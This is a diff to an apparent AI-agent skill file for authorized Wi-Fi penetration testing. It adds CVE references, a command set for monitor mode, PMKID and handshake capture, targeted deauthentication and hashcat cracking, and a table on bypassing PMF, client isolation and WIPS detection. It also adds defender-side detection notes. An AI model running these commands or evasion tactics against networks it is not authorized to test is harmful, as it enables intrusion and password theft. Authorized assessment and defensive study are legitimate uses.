@@ -1,7 +1,7 @@
 ---
 name: godmode-wifi
 description: "802.11 Wi-Fi attack-surface overview and entrypoint for authorized wireless assessments: standards (802.11a/b/g/n/ac/ax/be), 2.4/5/6 GHz bands and channels, security modes (Open/OWE, WEP, WPA/WPA2-PSK, WPA3-SAE, WPA/WPA2/WPA3-Enterprise 802.1X, WPS), frame types, and how MFP/802.11w changes the game. Routes you to the right godmode-wifi-* skill for recon, WPA2-PSK handshake/PMKID cracking, WPA3-SAE/Dragonblood, WPA-Enterprise evil-twin RADIUS, WPS Pixie Dust, or evil-twin/rogue-AP. Load this first when scoping any Wi-Fi/wireless engagement or when you need to pick the correct wireless sub-skill."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: wireless
 surface: "802.11 wireless networks"
@@ -64,6 +64,20 @@ sources:
     url: "https://www.fragattacks.com/"
     date: "2021-05"
     kind: research
+  - title: "Framing Frames: Bypassing Wi-Fi Encryption by Manipulating Transmit Queues (USENIX Security 2023)"
+    url: "https://www.usenix.org/conference/usenixsecurity23/presentation/schepers"
+    date: "2023-08"
+    kind: talk
+  - title: "NVD — CVE-2022-47522 (client-isolation bypass / MacStealer)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2022-47522"
+    date: "2023-04"
+    kind: cve
+  - title: "bettercap — Wi-Fi module documentation"
+    url: "https://www.bettercap.org/modules/wifi/"
+    kind: tool
+  - title: "wifite2 (kimocoder fork) — automated Wi-Fi auditor"
+    url: "https://github.com/kimocoder/wifite2"
+    kind: tool
 ---
 
 # Wi-Fi (802.11) — Attack Surface Overview & Router
@@ -161,7 +175,10 @@ Your monitor-mode scan must cover **all in-scope bands** — a 2.4 GHz-only adap
 
 | Date | Technique / CVE | Applies to | Notes |
 |---|---|---|---|
+| 2025-05 | **CVE-2025-27558** — FragAttacks variant against 802.11 mesh (AMPE) | mesh networks in current 802.11 draft | NVD notes it stems from an *incorrect fix* of CVE-2020-24588; verify affected builds before reporting. |
 | 2024-05 | **SSID Confusion — CVE-2023-52424** | all clients; WEP, WPA3 SAE-loop, 802.1X/EAP, Mesh AMPE, FILS | 802.11 does not bind SSID into key derivation; victim can be tricked onto a same-credential network with a different SSID, auto-disabling VPNs. Gollier & Vanhoef, WiSec '24. |
+| 2023-04 | **"Framing Frames" / MacStealer — CVE-2022-47522** | hotspot/enterprise nets with client isolation; APs buffering for sleeping clients | abuse the unprotected power-save bit + security-context override to make the AP leak queued frames in plaintext / group-key / all-zero key, or to spoof a victim MAC past client isolation. Schepers, Ranganathan & Vanhoef, USENIX Sec '23. |
+| 2022-01 | **CVE-2022-23303/23304** — SAE & EAP-pwd cache side-channels | hostapd/wpa_supplicant < 2.10 | *incomplete fix* of 2019-9494/9495; fixed in 2.10 (w1.fi/security/2022-1). See `godmode-wpa3-sae`. |
 | 2021-05 | **FragAttacks — CVE-2020-24586/24587/24588** (+ impl. CVEs 26139–26147) | virtually all Wi-Fi devices since 1997 | design flaws in frame aggregation/fragmentation; plaintext injection / fragment-cache abuse. |
 | 2019-08 | **Dragonblood — CVE-2019-9494/9495/9496/9497/9498/9499, CVE-2019-13377** | WPA3-SAE & EAP-pwd (hostapd/wpa_supplicant ≤2.8) | cache/timing side-channels + downgrade; see `godmode-wpa3-sae`. |
 | 2018-08 | **PMKID client-less attack** (hash mode 22000/16800) | WPA/WPA2-PSK APs with PMKID in RSN IE | capture without a client; see `godmode-wpa2-psk`. |
@@ -182,6 +199,52 @@ sudo airodump-ng --band abg wlan0mon   # a=5GHz, b/g=2.4GHz; add 6GHz band if ad
 
 ---
 
+## Command Arsenal
+
+Umbrella capture→crack pipeline and adapter/monitor-mode bring-up. The **exhaustive, per-tool, copy-paste set** — full aircrack-ng suite, hcxdumptool 6.3 flags, bettercap `wifi.*`, wifite2, kismet, hashcat modes, and the end-to-end pipelines per security mode — is in [`arsenal.md`](arsenal.md). Each sub-skill (`godmode-wifi-recon`, `godmode-wpa2-psk`, `godmode-wpa3-sae`, `godmode-wpa-enterprise`, `godmode-wps`) carries its own deeper arsenal.
+
+```bash
+# --- 0. adapter + monitor mode (regulatory domain FIRST - sets legal channels/power) ---
+sudo iw reg set US                       # correct country code for the TEST LOCATION
+sudo airmon-ng check kill                # stop NetworkManager/wpa_supplicant tug-of-war
+sudo airmon-ng start wlan0               # -> wlan0mon
+sudo aireplay-ng --test wlan0mon         # MUST say "Injection is working!" before active work
+
+# --- 1. classify everything in range (routes the decision tree) ---
+sudo airodump-ng --band abg -w survey --wps --manufacturer wlan0mon
+
+# --- 2a. WPA2-PSK: client-less PMKID (quietest) -> hashcat 22000 ---
+sudo hcxdumptool -i wlan0mon -w pmkid.pcapng --rds=1          # restrict to in-scope BSSIDs!
+hcxpcapngtool -o hash.hc22000 pmkid.pcapng
+hashcat -m 22000 hash.hc22000 rockyou.txt -r rules/best64.rule
+
+# --- 2b. WPA2-PSK: 4-way handshake (passive, or ONE targeted deauth if permitted) ---
+sudo airodump-ng -c <CH> --bssid <BSSID> -w cap wlan0mon
+sudo aireplay-ng --deauth 1 -a <BSSID> -c <CLIENT> wlan0mon   # single frame, never a flood
+
+# --- 2c. one-shot automation (wraps capture+convert+crack) ---
+sudo wifite -i wlan0mon --kill --dict rockyou.txt             # add --wps / --pmkid / -5 as scoped
+
+# --- 2d. bettercap interactive pipeline ---
+sudo bettercap -iface wlan0; # then: wifi.recon on; set wifi.handshakes.file hs.pcap; wifi.assoc all
+```
+
+See the decision tree above to pick the path; hand off to the matching `godmode-wifi-*` skill for the full workflow and OPSEC per mode.
+
+## Bypass Playbook & OPSEC
+
+Modern Wi-Fi defenses (PMF/802.11w, client isolation, WIPS, NAC) change which attacks are even possible. The **full cross-cutting bypass playbook** — PMF-aware method selection, client-isolation bypass (MacStealer/Framing Frames), regulatory-domain and DFS handling, rogue-AP/WIPS detection avoidance, MAC-randomization correlation — is in [`bypasses.md`](bypasses.md). Headline mapping:
+
+| Defense | What it blocks | Bypass / workaround |
+|---|---|---|
+| **PMF required (802.11w)** — WPA3, 6 GHz, hardened WPA2 | spoofed deauth/disassoc (classic eviction) | go **client-less PMKID** or **passive** capture; for Enterprise rely on method negotiation, not eviction; unprotected deauths are now *detection bait* |
+| **Client isolation / "AP isolation"** | station-to-station traffic | **CVE-2022-47522** MAC-spoof + power-save security-context override to intercept victim-destined frames (`godmode-krack-fragattacks`) |
+| **WIPS rogue-AP containment** | evil-twin / downgrade APs | match BSSID OUI + RSN exactly, minimize beacon airtime, prefer targeted (one-client) rather than broadcast operations, randomize source MAC |
+| **Regulatory domain / DFS lockout** | TX on high/DFS 5 GHz + all 6 GHz | `iw reg set` to the correct domain; a mis-set domain silently hides channels and is the #1 cause of "incomplete scope" |
+| **MAC randomization (modern clients)** | tracking stations by MAC | correlate by probe-content/timing/sequence number, not MAC alone (`godmode-wifi-recon`) |
+
+---
+
 ## Detection / Defender View
 
 This overview-level guidance applies across all Wi-Fi attacks; per-attack specifics are in each sub-skill.
@@ -191,6 +254,8 @@ This overview-level guidance applies across all Wi-Fi attacks; per-attack specif
 - **Rogue-AP correlation:** an SSID appearing on an unexpected channel, BSSID, or OUI; a known SSID suddenly advertised with weaker RSN (downgrade indicator for `godmode-wpa3-sae`/`godmode-wpa-enterprise`).
 - **RADIUS logs:** evil-twin Enterprise attacks surface as EAP auth attempts to an unknown NAS / MSCHAPv2 failures (`godmode-wpa-enterprise`).
 - **Spectrum/airtime anomalies:** jamming or heavy injection shows as airtime utilization spikes and elevated retransmits.
+- **NAC / 802.1X logging:** RADIUS/NAC (Cisco ISE, Aruba ClearPass, FreeRADIUS) records authentications per BSSID/NAS-Identifier and endpoint posture; unknown NAS, off-hours auths, and EAP method anomalies are the Enterprise-side tells (`godmode-wpa-enterprise`).
+- **Known WIPS platforms:** Cisco CleanAir/DNA, Aruba/Mist AI, Ekahau, Arista (Mojo) AirTight, WatchGuard, TP-Link Omada — they baseline authorized BSSIDs and alert on new/spoofed ones and management-frame floods; assume anything transmitting is logged.
 
 ## Remediation
 
@@ -235,4 +300,6 @@ sudo airodump-ng --band abg wlan0mon            # classify ENC/AUTH per target
 - Dragonblood (Vanhoef & Ronen, 2019) — https://papers.mathyvanhoef.com/dragonblood.pdf
 - FragAttacks (Vanhoef, 2021) — https://www.fragattacks.com/
 - SSID Confusion — CVE-2023-52424 — https://nvd.nist.gov/vuln/detail/CVE-2023-52424
+- Framing Frames / MacStealer — CVE-2022-47522, USENIX Sec '23 — https://www.usenix.org/conference/usenixsecurity23/presentation/schepers
 - KRACK (Vanhoef, 2017) — https://www.krackattacks.com/
+- Full command arsenal: [`arsenal.md`](arsenal.md) · Cross-cutting bypass/OPSEC: [`bypasses.md`](bypasses.md)
